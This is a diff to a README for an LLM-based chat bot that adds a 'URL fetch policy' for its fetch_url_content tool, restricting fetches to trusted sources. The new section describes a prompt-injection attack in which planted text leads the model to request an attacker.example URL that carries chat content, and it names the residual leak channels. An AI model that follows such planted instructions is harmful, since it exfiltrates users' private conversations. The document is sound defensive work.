@@ -144,8 +144,8 @@ Stored prompt templates use Go's [`text/template`](https://pkg.go.dev/text/templ
 - `summarize` – `{{.Language}}`, `{{.MaxLength}}`
 - `image_recognition` – `{{.Language}}`
 
-Global fields: `character_name`, `language`, `gender`, `default_interactivity_mode`, `default_auto_summary_enabled`, `show_reply_previews`, `default_preview_mode`, `keep_tool_history`, `web_search_enabled`, `image_generation_enabled`, `chat_model`, `summarize_model`, `image_recognition_model`, `image_generation_model`, `systemone_model`, `default_interaction_profile`, `decision_instructions`.
-Per-chat fields: `character_name`, `language`, `gender`, `interactivity_mode`, `auto_summary_enabled`, `preview_mode`, `keep_tool_history`, `web_search_enabled`, `image_generation_enabled`, `chat_model`, `systemone_model`, `interaction_profile`, `decision_instructions`.
+Global fields: `character_name`, `language`, `gender`, `default_interactivity_mode`, `default_auto_summary_enabled`, `show_reply_previews`, `default_preview_mode`, `keep_tool_history`, `web_search_enabled`, `url_fetch_policy`, `image_generation_enabled`, `chat_model`, `summarize_model`, `image_recognition_model`, `image_generation_model`, `systemone_model`, `default_interaction_profile`, `decision_instructions`.
+Per-chat fields: `character_name`, `language`, `gender`, `interactivity_mode`, `auto_summary_enabled`, `preview_mode`, `keep_tool_history`, `web_search_enabled`, `url_fetch_policy`, `image_generation_enabled`, `chat_model`, `systemone_model`, `interaction_profile`, `decision_instructions`.
 
 ## Usage
 
@@ -174,7 +174,7 @@ Ordinary chat replies always use the tool-capable chat workflow. `LLM__FEATURES_
 - `get_current_time` for time-sensitive reasoning and schedule anchoring
 - `datetime_math` for exact datetime diff, shift, weekday, and timezone conversion
 - `datetime_format` for compact user-facing timestamp formatting
-- `fetch_url_content` for explicit link-analysis requests in free-form chat (returns the article as Markdown when structure is available)
+- `fetch_url_content` for opening links that matter to the conversation and reading search results, within the chat's URL fetch policy (see "URL fetch policy"; returns the article as Markdown when structure is available)
 - `list_recent_images` for identifying recent image-bearing messages by `message_id` in the current chat/topic (while image recognition is enabled)
 - `analyze_image` for re-analyzing one of those images under the model's own focused prompt (while image recognition is enabled; each call is a paid recognition request)
 - `search_history` for indexed keyword and fuzzy full in-memory history lookup in the current chat/topic
@@ -294,6 +294,39 @@ in the admin UI (`🛠 Tools` section):
   it (`tool_unavailable`) without contacting the search provider.
 - The permission can only narrow an existing capability: without a configured `SEARCH__BACKEND` the tool is never
   registered, and the setting is hidden from the admin UI.
+
+### URL fetch policy
+
+Text planted in a web page, a search result or a chat message can ask the model to request something like
+`https://attacker.example/?d=<chat content>`. The URL fetch policy limits which URLs `fetch_url_content` may open. It
+is a runtime setting (`URL fetching` in the `🛠 Tools` section) with a global value and a per-chat override:
+
+| Value | Admin UI label | Behavior |
+|---|---|---|
+| `known_only` (default) | `Known links only` | Only URLs that already appear in a trusted source |
+| `unrestricted` | `Any URL` | Any URL that passes the network checks |
+| `off` | `Off` | The tool is not offered to the model, and a call to it is rejected |
+
+Under `known_only` the trusted sources are:
+
+- messages of chat members still in the in-memory history of the current chat/topic, including hidden link targets;
+- the triggering message and the message it replies to, even after they have left history;
+- URLs returned by `search_web` in the current chat/topic (the newest 64, kept in memory only and dropped with the
+  conversation).
+
+Never trusted: the bot's own messages, history summaries, links inside fetched pages and MCP tool results.
+
+The whole URL has to match. Only letter case of the scheme and host, a default port and the `#fragment` are ignored,
+and the request is made in that normalized form. Redirects of a permitted URL are followed with the usual per-hop
+network checks. `/summarize` and the auto-summarizer fetch URLs that users supplied and are not affected.
+
+What `known_only` costs: the model cannot open a URL from memory, cannot follow a link from one fetched page to the
+next, and cannot open links that have left history, were written without `http://` or `https://`, or that it rewrote
+(for example by dropping tracking parameters). A restart clears history and remembered search results.
+
+This narrows the leak, it does not close it: someone who can plant several URLs in a trusted source can still learn a
+little from which one gets fetched. Messages of other bots count as chat messages, and so does a bot reply that a
+member forwards or copies. The policy covers tool calls only, not what Telegram does with a URL written in a reply.
 
 ### Image generation
 
@@ -551,7 +584,7 @@ dismisses a pending input and reopens the panel. Sessions are ephemeral and expi
   | `🤖 Models` | generation, summarize, image recognition, image generation, System One decision | generation, System One decision |
   | `🧠 Interactivity` | interactivity mode, interaction profile, System One decision model | same |
   | `💬 Replies & summaries` | auto summary, show reply previews, preview mode | auto summary, preview mode |
-  | `🛠 Tools` | keep tool history, web search, image generation | same |
+  | `🛠 Tools` | keep tool history, web search, URL fetching, image generation | same |
   | `📝 Prompts` | chat, summarize, image recognition, decision instructions | same |
 
 - **Field editor** — enum and on/off settings are buttons; in a chat the first option is `Use global`. Text fields ask
